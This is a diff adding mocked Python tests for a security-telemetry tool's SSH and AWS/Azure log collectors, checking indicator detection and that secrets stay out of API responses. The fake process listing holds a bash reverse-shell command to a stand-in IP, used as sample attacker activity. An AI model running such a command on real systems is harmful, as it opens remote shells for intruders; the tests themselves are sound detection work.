@@ -1,10 +1,13 @@
+import json
 import socket
 import time
-from unittest.mock import patch
+from types import SimpleNamespace
+from unittest.mock import MagicMock, patch
 
 from fastapi.testclient import TestClient
 
 from src.api import app
+from src.collectors.cloud_collector import collect_aws_cloudtrail, collect_azure_activity_logs
 from src.collectors.host_scraper import collect_live_host_telemetry, collect_network_sockets, collect_processes
 from src.collectors.live_ingest import (
     SyslogUDPReceiver,
@@ -12,6 +15,7 @@ from src.collectors.live_ingest import (
     get_live_buffer,
     ingest_webhook_events,
 )
+from src.collectors.ssh_collector import collect_remote_ssh_telemetry, parse_ss_output
 from src.collectors.watch_folder import scan_watch_folder
 
 
@@ -142,3 +146,203 @@ def test_api_live_collector_endpoints(tmp_path):
     )
     assert stix_resp.status_code == 200
     assert stix_resp.json()["type"] == "bundle"
+
+
+def test_ssh_collector_mocked_and_api():
+    ss_out = (
+        "Netid State Recv-Q Send-Q Local Address:Port Peer Address:Port Process\n"
+        "tcp ESTAB 0 0 10.0.1.5:51234 198.51.100.44:4444 users:((\"bash\",pid=902,fd=3))\n"
+        "tcp LISTEN 0 128 127.0.0.1:8000 0.0.0.0:* users:((\"uvicorn\",pid=101,fd=4))\n"
+    )
+    ss_arts = parse_ss_output(ss_out, "prod-web-02")
+    assert len(ss_arts) == 2
+    assert ss_arts[0].source_type == "HOST_NETSTAT"
+    assert ss_arts[0].ioc_detected == "198.51.100.44"
+
+    def _make_channel_result(out_text: str, rc: int = 0):
+        stdout = MagicMock()
+        stdout.read.return_value = out_text.encode("utf-8")
+        stdout.channel.recv_exit_status.return_value = rc
+        stderr = MagicMock()
+        stderr.read.return_value = b""
+        return None, stdout, stderr
+
+    def fake_exec(cmd, timeout=12):
+        if cmd.startswith("uname -s"):
+            return _make_channel_result("Linux\nprod-web-02\n")
+        if cmd.startswith("ps -eo"):
+            return _make_channel_result(
+                "PID USER COMMAND\n"
+                "101 root /usr/sbin/sshd -D\n"
+                "902 www-data bash -i >& /dev/tcp/198.51.100.44/4444 0>&1\n"
+            )
+        if cmd.startswith("lsof -i"):
+            return _make_channel_result(
+                "COMMAND PID USER FD TYPE DEVICE SIZE/OFF NODE NAME\n"
+                "bash 902 www-data 3u IPv4 0x1 0t0 TCP 10.0.1.5:51234->198.51.100.44:4444 (ESTABLISHED)\n"
+            )
+        if "/var/log/auth.log" in cmd:
+            return _make_channel_result(
+                "Oct 12 10:15:00 prod-web-02 sshd[441]: Failed password for root from 203.0.113.77 port 55221 ssh2\n"
+                "Oct 12 10:16:00 prod-web-02 sudo: www-data : USER=root ; COMMAND=/bin/bash -i\n"
+            )
+        return _make_channel_result("", rc=1)
+
+    mock_client = MagicMock()
+    mock_client.exec_command.side_effect = fake_exec
+
+    with patch("src.collectors.ssh_collector.paramiko.SSHClient", return_value=mock_client):
+        res = collect_remote_ssh_telemetry(
+            host="10.0.1.5",
+            username="ubuntu",
+            password="supersecret-ssh-password",
+            include_processes=True,
+            include_sockets=True,
+            include_logs=True,
+        )
+
+    assert res["remote_os"] == "Linux"
+    assert res["hostname"] == "prod-web-02"
+    assert res["sources"]["processes"] == 2
+    assert res["sources"]["network_sockets"] == 1
+    assert res["sources"]["auth_security_logs"] == 2
+    assert res["sources"]["sigma_matches"] >= 1
+    iocs = {a.ioc_detected for a in res["artifacts"] if a.ioc_detected}
+    assert "198.51.100.44" in iocs
+    assert "203.0.113.77" in iocs
+    mock_client.close.assert_called_once()
+
+    client = TestClient(app)
+    bad = client.post(
+        "/api/v1/collect/ssh",
+        json={"host": "bad host name!", "username": "ubuntu", "auto_investigate": False},
+    )
+    assert bad.status_code == 400
+
+    with patch("src.api.collect_remote_ssh_telemetry", return_value=res):
+        ok = client.post(
+            "/api/v1/collect/ssh",
+            json={
+                "host": "10.0.1.5",
+                "username": "ubuntu",
+                "password": "supersecret-ssh-password",
+                "auto_investigate": False,
+            },
+        )
+    assert ok.status_code == 200
+    body = ok.json()
+    assert body["hostname"] == "prod-web-02"
+    assert body["case_id"] is None
+    assert body["artifacts_count"] == len(res["artifacts"])
+    assert "supersecret-ssh-password" not in ok.text
+
+
+def test_cloud_collector_aws_and_azure_mocked_and_api():
+    ct_events = {
+        "Events": [
+            {
+                "CloudTrailEvent": json.dumps({
+                    "eventTime": "2026-10-12T07:30:00Z",
+                    "eventName": "CreateAccessKey",
+                    "eventSource": "iam.amazonaws.com",
+                    "sourceIPAddress": "198.51.100.99",
+                    "userIdentity": {"userName": "dev-ops"},
+                })
+            },
+            {
+                "CloudTrailEvent": json.dumps({
+                    "eventTime": "2026-10-12T07:32:00Z",
+                    "eventName": "StopLogging",
+                    "eventSource": "cloudtrail.amazonaws.com",
+                    "sourceIPAddress": "203.0.113.55",
+                    "userIdentity": {"userName": "attacker"},
+                })
+            },
+        ]
+    }
+    captured_headers = {}
+
+    def fake_aws_post(url, headers=None, data=None, timeout=15):
+        captured_headers.update(headers or {})
+        return SimpleNamespace(status_code=200, json=lambda: ct_events, text="")
+
+    with patch("src.collectors.cloud_collector.requests.post", side_effect=fake_aws_post):
+        aws_res = collect_aws_cloudtrail(
+            access_key_id="AKIAIOSFODNN7EXAMPLE",
+            secret_access_key="wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY",
+            region="us-east-1",
+        )
+
+    assert aws_res["provider"] == "AWS CloudTrail"
+    assert aws_res["raw_events_count"] == 2
+    assert captured_headers.get("X-Amz-Target") == "CloudTrail_20131101.LookupEvents"
+    assert "AWS4-HMAC-SHA256" in captured_headers.get("Authorization", "")
+    assert any(a.source_type == "CLOUD_AWS_CLOUDTRAIL" for a in aws_res["artifacts"])
+    assert any(a.ioc_detected == "203.0.113.55" for a in aws_res["artifacts"])
+
+    def fake_azure_post(url, data=None, timeout=15):
+        return SimpleNamespace(status_code=200, json=lambda: {"access_token": "az-tok-xyz"}, text="")
+
+    def fake_azure_get(url, headers=None, params=None, timeout=15):
+        assert headers["Authorization"] == "Bearer az-tok-xyz"
+        return SimpleNamespace(
+            status_code=200,
+            json=lambda: {
+                "value": [
+                    {
+                        "eventTimestamp": "2026-10-12T08:00:00Z",
+                        "operationName": {"value": "Microsoft.Authorization/roleAssignments/write"},
+                        "caller": "admin@corp.onmicrosoft.com",
+                        "status": {"value": "Succeeded"},
+                        "httpRequest": {"clientIpAddress": "185.220.101.9"},
+                    }
+                ]
+            },
+            text="",
+        )
+
+    with patch("src.collectors.cloud_collector.requests.post", side_effect=fake_azure_post), \
+         patch("src.collectors.cloud_collector.requests.get", side_effect=fake_azure_get):
+        az_res = collect_azure_activity_logs(
+            subscription_id="11111111-2222-3333-4444-555555555555",
+            tenant_id="aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee",
+            client_id="ffffffff-1111-2222-3333-444444444444",
+            client_secret="az-client-secret-value",
+        )
+
+    assert az_res["provider"] == "Azure Activity Logs"
+    assert az_res["raw_events_count"] == 1
+    assert any(a.source_type == "CLOUD_AZURE_ACTIVITY" for a in az_res["artifacts"])
+    assert any(a.ioc_detected == "185.220.101.9" for a in az_res["artifacts"])
+
+    client = TestClient(app)
+    bad = client.post("/api/v1/collect/cloud", json={"provider": "gcp", "auto_investigate": False})
+    assert bad.status_code == 400
+
+    with patch("src.api.collect_aws_cloudtrail", return_value=aws_res):
+        ok_aws = client.post(
+            "/api/v1/collect/cloud",
+            json={
+                "provider": "aws",
+                "aws_access_key_id": "AKIAIOSFODNN7EXAMPLE",
+                "aws_secret_access_key": "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY",
+                "auto_investigate": False,
+            },
+        )
+    assert ok_aws.status_code == 200
+    assert ok_aws.json()["provider"] == "AWS CloudTrail"
+    assert "wJalrXUtnFEMI" not in ok_aws.text
+
+    with patch("src.api.collect_azure_activity_logs", return_value=az_res):
+        ok_az = client.post(
+            "/api/v1/collect/cloud",
+            json={
+                "provider": "azure",
+                "azure_subscription_id": "11111111-2222-3333-4444-555555555555",
+                "azure_bearer_token": "az-tok-xyz",
+                "auto_investigate": False,
+            },
+        )
+    assert ok_az.status_code == 200
+    assert ok_az.json()["provider"] == "Azure Activity Logs"
+    assert "az-tok-xyz" not in ok_az.text
